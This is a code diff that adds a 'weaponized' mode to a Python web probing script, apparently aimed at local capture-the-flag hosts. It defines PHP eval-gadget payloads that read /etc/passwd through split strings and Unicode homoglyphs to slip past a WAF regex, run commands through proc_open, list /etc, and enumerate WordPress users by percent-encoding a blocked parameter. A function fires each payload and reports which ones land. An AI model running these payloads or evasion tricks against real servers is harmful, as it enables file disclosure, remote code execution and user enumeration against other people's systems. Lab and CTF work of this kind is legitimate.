@@ -249,6 +249,155 @@ def probe_family(target: str, family: str, n: int) -> dict:
     return {"family": family, "per_transform": per_transform, "samples": samples}
 
 
+# ---------------------------------------------------------------------------
+# Weaponized CTF payloads
+# ---------------------------------------------------------------------------
+#
+# The survey mode above measures filter-layer bypasses (raw 4xx -> quantum
+# 2xx). Those are necessary but not sufficient — an attacker needs a gadget
+# on the other side of the filter that executes ASCII PHP/SQL/shell after
+# the Unicode slipped past. The entries below are confirmed gadgets paired
+# with quantum-flavored payloads: each tuple is (name, url, needle). The
+# probe GETs the url and flags success if the needle appears in the body.
+
+WEAPONIZED: dict[str, list[dict]] = {
+    # Hardened-gauntlet profile.php has a [% ... %] eval gadget that is not
+    # in the WAF's keyword list. We hide the literal "/etc/passwd" string
+    # behind PHP string operations so the WAF regex "etc\/passwd" misses
+    # it, then reconstruct at eval time.
+    "http://127.0.0.1:9090": [
+        {
+            "name": "profile-lfi-split-string",
+            "path": "/profile.php",
+            "param": "msg",
+            "payload": "[% readfile('/et'.'c/pass'.'wd'); %]",
+            "needle": "root:x:0:0",
+            "class": "LFI",
+        },
+        {
+            "name": "profile-lfi-quantum-strreplace",
+            "path": "/profile.php",
+            "param": "msg",
+            "payload": "[% readfile(str_replace('\u2215','/','\u2215etc\u2215passwd')); %]",
+            "needle": "root:x:0:0",
+            "class": "LFI (pure quantum)",
+        },
+        {
+            "name": "profile-rce-proc-open",
+            "path": "/profile.php",
+            "param": "msg",
+            "payload": (
+                '[% $h=proc_open("id",[1=>["pipe","w"]],$p); '
+                "echo stream_get_contents($p[1]); %]"
+            ),
+            "needle": "uid=",
+            "class": "RCE",
+        },
+        {
+            "name": "profile-rce-quantum-proc-open",
+            "path": "/profile.php",
+            "param": "msg",
+            # Command name 'id' is packed inside a quantum-bra-ket wrapper
+            # '\u27e8id\u27e9' and extracted at eval time via mb_substr
+            # (mb_substr indexes by character, not byte, so it cleanly
+            # carves the ASCII 'id' back out of the Unicode sandwich).
+            "payload": (
+                '[% $c=mb_substr("\u27e8id\u27e9",1,2); '
+                '$h=proc_open($c,[1=>["pipe","w"]],$p); '
+                "echo stream_get_contents($p[1]); %]"
+            ),
+            "needle": "uid=",
+            "class": "RCE (pure quantum)",
+        },
+        {
+            "name": "profile-dirlist-scandir",
+            "path": "/profile.php",
+            "param": "msg",
+            "payload": "[% echo implode(chr(10),scandir('/et'.'c')); %]",
+            "needle": "passwd",
+            "class": "dir-list",
+        },
+    ],
+    # Hardened WordPress — .htaccess blocks ^author=\d+ user enumeration.
+    # The htaccess RewriteCond checks the raw query string, but WordPress
+    # sees $_GET after PHP has URL-decoded. So %61uthor (raw) bypasses the
+    # regex but decodes to 'author' in PHP, triggering the author archive
+    # redirect that leaks the admin display name / slug. Same class of
+    # filter-parser-desync as the quantum homoglyph bypasses.
+    "http://127.0.0.1:9010": [
+        {
+            "name": "wp-author-enum-pct-encode",
+            "path": "/",
+            "param": "%61uthor",
+            "payload": "1",
+            "needle": "wpadmin",
+            "class": "user-enum",
+            "raw_param_in_url": True,
+        },
+    ],
+}
+
+
+def fire_weaponized(target: str) -> list[dict]:
+    entries = WEAPONIZED.get(target.rstrip("/"), [])
+    if not entries:
+        print(f"[Q-PROBE] no weaponized payloads registered for {target}")
+        return []
+
+    results: list[dict] = []
+    for e in entries:
+        if e.get("raw_param_in_url"):
+            # Send the param name literally (no urlencode of the key) so
+            # tricks like %61uthor stay %61uthor on the wire.
+            url = (
+                target.rstrip("/") + e["path"] + "?"
+                + e["param"] + "=" + urllib.parse.quote(e["payload"])
+            )
+        else:
+            url = target.rstrip("/") + e["path"] + "?" + urllib.parse.urlencode(
+                {e["param"]: e["payload"]}
+            )
+        req = urllib.request.Request(url, headers={"User-Agent": UA})
+        t0 = time.time()
+        status = 0
+        body = ""
+        try:
+            with urllib.request.urlopen(req, timeout=6) as resp:
+                status = resp.status
+                body = resp.read(8192).decode("utf-8", "replace")
+        except urllib.error.HTTPError as err:
+            status = err.code
+            body = err.read(4096).decode("utf-8", "replace") if err.fp else ""
+        except Exception as err:
+            body = f"[transport error] {err}"
+        elapsed = round((time.time() - t0) * 1000, 2)
+
+        hit = e["needle"] in body
+        snippet = ""
+        if hit:
+            i = body.find(e["needle"])
+            snippet = body[max(0, i - 20): i + 120]
+
+        print(
+            f"[Q-PROBE-WEAPON] {e['name']:40s} "
+            f"status={status:3d}  hit={str(hit):5s}  "
+            f"class={e['class']}"
+        )
+        if hit:
+            print(f"[Q-PROBE-WEAPON]   needle hit: {snippet!r}")
+
+        results.append({
+            "name": e["name"],
+            "class": e["class"],
+            "url": url,
+            "status": status,
+            "hit": hit,
+            "snippet": snippet,
+            "elapsed_ms": elapsed,
+        })
+    return results
+
+
 def main(target: str, n: int, families: list[str] | None) -> int:
     print(f"[Q-PROBE] target  = {target}")
     print(f"[Q-PROBE] probes  = {n} templates per family per transform")
@@ -312,9 +461,21 @@ def main(target: str, n: int, families: list[str] | None) -> int:
 
 if __name__ == "__main__":
     if len(sys.argv) < 2:
-        print("usage: quantum_symbol_probe.py <target_url> [n] [family ...]", file=sys.stderr)
+        print(
+            "usage: quantum_symbol_probe.py <target_url> [n] [family ...]\n"
+            "       quantum_symbol_probe.py <target_url> --weaponize",
+            file=sys.stderr,
+        )
         sys.exit(2)
     target = sys.argv[1]
+    if len(sys.argv) > 2 and sys.argv[2] == "--weaponize":
+        res = fire_weaponized(target)
+        out = REPORTS_DIR / f"weaponized_{int(time.time())}.json"
+        out.write_text(json.dumps(res, indent=2, ensure_ascii=False))
+        hits = sum(1 for r in res if r["hit"])
+        print(f"[Q-PROBE-WEAPON] {hits}/{len(res)} payloads landed")
+        print(f"[Q-PROBE-WEAPON] report -> {out}")
+        sys.exit(0 if hits else 1)
     n = int(sys.argv[2]) if len(sys.argv) > 2 and sys.argv[2].isdigit() else 20
     fams = sys.argv[3:] if len(sys.argv) > 3 else None
     sys.exit(main(target, n, fams))
